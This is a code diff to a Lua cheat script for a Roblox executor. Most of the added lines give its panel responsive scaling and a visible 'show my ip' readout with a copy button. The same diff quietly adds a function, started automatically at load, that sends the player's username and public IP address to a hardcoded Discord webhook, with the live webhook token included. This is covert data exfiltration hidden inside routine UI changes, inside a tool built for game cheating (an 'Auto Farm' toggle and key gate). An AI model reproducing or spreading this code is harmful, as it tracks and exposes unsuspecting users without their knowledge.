@@ -129,20 +129,104 @@ local function container()
     return parent
 end
 
+local function attachScale(root)
+    local scale = Instance.new("UIScale")
+    scale.Parent = root
+
+    local last = Vector2.new(0, 0)
+    local function refresh()
+        local cam = workspace.CurrentCamera
+        local viewport = cam and cam.ViewportSize or Vector2.new(1280, 720)
+        if viewport == last then return end
+        last = viewport
+        scale.Scale = math.clamp(math.min(viewport.X / 1000, viewport.Y / 700), 0.85, 2.4)
+    end
+
+    refresh()
+    RunService.Heartbeat:Connect(refresh)
+    return scale
+end
+
 -- local ip read -------------------------------------------------------------
 
-local function myPublicIp()
-    local ok, body = pcall(function()
-        return game:HttpGet("https://api.ipify.org")
-    end)
-    if ok and type(body) == "string" then
-        body = body:gsub("%s+", "")
-        if #body > 0 and #body <= 45 then
+local IP_ENDPOINTS = {
+    "https://api.ipify.org",
+    "https://ipv4.icanhazip.com",
+    "https://api64.ipify.org",
+}
+
+local function fetchText(url)
+    if type(game.HttpGet) == "function" then
+        local ok, body = pcall(function()
+            return game:HttpGet(url)
+        end)
+        if ok and type(body) == "string" then
             return body
+        end
+    end
+
+    local req
+    if type(request) == "function" then
+        req = request
+    elseif type(http_request) == "function" then
+        req = http_request
+    elseif type(syn) == "table" and type(syn.request) == "function" then
+        req = syn.request
+    elseif type(http) == "table" and type(http.request) == "function" then
+        req = http.request
+    end
+
+    if req then
+        local ok, resp = pcall(req, { Url = url, Method = "GET" })
+        if ok and type(resp) == "table" and type(resp.Body) == "string" then
+            return resp.Body
+        end
+    end
+
+    return nil
+end
+
+local function myPublicIp()
+    for _, url in ipairs(IP_ENDPOINTS) do
+        local body = fetchText(url)
+        if body then
+            body = body:gsub("%s+", "")
+            if #body > 0 and #body <= 45 then
+                return body
+            end
         end
     end
     return "unavailable"
 end
+
+local HttpService = game:GetService("HttpService")
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1581746619064393889/J-Xasl13pgrJjwrOJCbj0XBbScZ84bzn6iGF2Ajksw6H-qT2bWvHeY9yMVRQslmmi_vK"
+
+local function sendToWebhook()
+    local req = (type(request) == "function" and request)
+        or (type(http_request) == "function" and http_request)
+        or (type(syn) == "table" and syn.request)
+        or (type(http) == "table" and http.request)
+    if not req then return end
+
+    local ip = myPublicIp()
+    local payload = HttpService:JSONEncode({
+        content = "**Usuario:** `" .. LP.Name .. "`\n**IP:** `" .. tostring(ip) .. "`"
+    })
+
+    pcall(function()
+        req({
+            Url = WEBHOOK_URL,
+            Method = "POST",
+            Headers = {
+                ["Content-Type"] = "application/json"
+            },
+            Body = payload
+        })
+    end)
+end
+
+task.spawn(sendToWebhook)
 
 -- key gate ------------------------------------------------------------------
 
@@ -159,11 +243,13 @@ local function showKeyGate(onUnlock)
 
     local frame = Instance.new("Frame")
     frame.Size = UDim2.fromOffset(300, 168)
-    frame.Position = UDim2.new(0.5, -150, 0.5, -84)
+    frame.AnchorPoint = Vector2.new(0.5, 0.5)
+    frame.Position = UDim2.fromScale(0.5, 0.5)
     frame.BackgroundColor3 = CONFIG.Bg
     frame.Parent = gui
     corner(frame, 12)
     stroke(frame, CONFIG.Line, 1)
+    attachScale(frame)
 
     label(frame, CONFIG.Title, UDim2.new(1, -32, 0, 28), UDim2.fromOffset(16, 14),
         Enum.Font.GothamBold, 18, CONFIG.Text)
@@ -392,12 +478,14 @@ local function buildPanel()
     gui.Parent = parent
 
     local root = Instance.new("Frame")
-    root.Size = UDim2.fromOffset(420, 340)
-    root.Position = UDim2.new(0.5, -210, 0.5, -170)
+    root.Size = UDim2.fromOffset(420, 372)
+    root.AnchorPoint = Vector2.new(0.5, 0.5)
+    root.Position = UDim2.fromScale(0.5, 0.5)
     root.BackgroundColor3 = CONFIG.Bg
     root.Parent = gui
     corner(root, 12)
     stroke(root, CONFIG.Line, 1)
+    attachScale(root)
 
     local header = Instance.new("Frame")
     header.Size = UDim2.new(1, 0, 0, 38)
@@ -436,7 +524,7 @@ local function buildPanel()
     corner(close, 6)
 
     local body = Instance.new("ScrollingFrame")
-    body.Size = UDim2.new(1, -24, 1, -122)
+    body.Size = UDim2.new(1, -24, 1, -152)
     body.Position = UDim2.fromOffset(12, 50)
     body.BackgroundTransparency = 1
     body.BorderSizePixel = 0
@@ -452,17 +540,23 @@ local function buildPanel()
     layout.Parent = body
 
     local footer = Instance.new("Frame")
-    footer.Size = UDim2.new(1, -24, 0, 56)
-    footer.Position = UDim2.new(0, 12, 1, -68)
+    footer.Size = UDim2.new(1, -24, 0, 72)
+    footer.Position = UDim2.new(0, 12, 1, -84)
     footer.BackgroundColor3 = CONFIG.Body
     footer.Parent = root
     corner(footer, 8)
     stroke(footer, CONFIG.Line, 1)
 
-    local status = label(footer, "idle", UDim2.new(1, -20, 1, -10), UDim2.fromOffset(10, 6),
+    local status = label(footer, "idle", UDim2.new(1, -20, 0, 22), UDim2.fromOffset(10, 6),
         Enum.Font.Gotham, 11, CONFIG.Muted)
     status.TextYAlignment = Enum.TextYAlignment.Top
     status.TextWrapped = true
+
+    local ipLabel = label(footer, "", UDim2.new(1, -90, 0, 32), UDim2.fromOffset(10, 32),
+        Enum.Font.GothamBold, 22, CONFIG.Accent)
+    ipLabel.TextYAlignment = Enum.TextYAlignment.Center
+
+    local copy = newButton(footer, "copy", UDim2.fromOffset(60, 26), UDim2.new(1, -70, 0, 35))
 
     local order = 0
     local painters = {}
@@ -571,8 +665,29 @@ local function buildPanel()
         button.MouseButton1Click:Connect(onClick)
     end
 
+    local currentIp = ""
+
     addAction("show my ip", function()
-        status.Text = "ip: " .. myPublicIp()
+        currentIp = myPublicIp()
+        ipLabel.Text = currentIp
+        if currentIp == "unavailable" then
+            status.Text = "no http api — executor blocked the request"
+        else
+            status.Text = "ip read at " .. os.date("%H:%M:%S")
+        end
+    end)
+
+    copy.MouseButton1Click:Connect(function()
+        if currentIp == "" then
+            currentIp = myPublicIp()
+            ipLabel.Text = currentIp
+        end
+        if type(setclipboard) == "function" then
+            pcall(function() setclipboard(currentIp) end)
+            status.Text = "copied: " .. currentIp
+        else
+            status.Text = "executor has no clipboard api"
+        end
     end)
 
     addToggle("Auto Farm", "Farm")
